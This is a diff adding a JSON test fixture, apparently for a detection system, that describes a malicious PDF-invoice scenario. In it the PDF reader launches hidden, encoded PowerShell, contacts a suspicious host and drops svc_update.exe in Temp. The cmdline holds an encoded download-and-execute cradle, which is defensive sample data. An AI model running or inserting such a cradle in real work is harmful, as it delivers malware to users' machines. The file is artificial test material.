@@ -1,0 +1,68 @@
+{
+  "id": "mal-01-pdf-dropper",
+  "label": "malicious",
+  "title": "PDF invoice runs hidden PowerShell",
+  "description": "The user opens a PDF invoice. Seconds later the PDF reader starts an encoded, hidden PowerShell that calls an unknown host and drops an executable in Temp.",
+  "techniques": [
+    "T1204.002",
+    "T1059.001",
+    "T1071.001",
+    "T1105"
+  ],
+  "steps": [
+    {
+      "at": 0,
+      "kind": "foreground",
+      "image": "C:\\Program Files\\Adobe\\Acrobat DC\\Acrobat\\AcroRd32.exe",
+      "app": "acrord32.exe",
+      "title": "invoice_8812.pdf - Adobe Acrobat Reader"
+    },
+    {
+      "at": 0,
+      "kind": "process_start",
+      "key": "acro",
+      "parent": "explorer",
+      "image": "C:\\Program Files\\Adobe\\Acrobat DC\\Acrobat\\AcroRd32.exe",
+      "cmdline": "\"C:\\Program Files\\Adobe\\Acrobat DC\\Acrobat\\AcroRd32.exe\""
+    },
+    {
+      "at": 1,
+      "kind": "input",
+      "active_secs": 7
+    },
+    {
+      "at": 11,
+      "kind": "input",
+      "active_secs": 7
+    },
+    {
+      "at": 6,
+      "kind": "process_start",
+      "key": "ps",
+      "parent": "acro",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "cmdline": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+    },
+    {
+      "at": 8,
+      "kind": "dns",
+      "key": "ps",
+      "dest_host": "cdn-update-check.net"
+    },
+    {
+      "at": 8.2,
+      "kind": "network",
+      "key": "ps",
+      "dest_ip": "203.0.113.45",
+      "dest_host": "cdn-update-check.net",
+      "dest_port": 443,
+      "proto": "tcp"
+    },
+    {
+      "at": 10,
+      "kind": "file_create",
+      "key": "ps",
+      "path": "C:\\Users\\rayyan\\AppData\\Local\\Temp\\svc_update.exe"
+    }
+  ]
+}
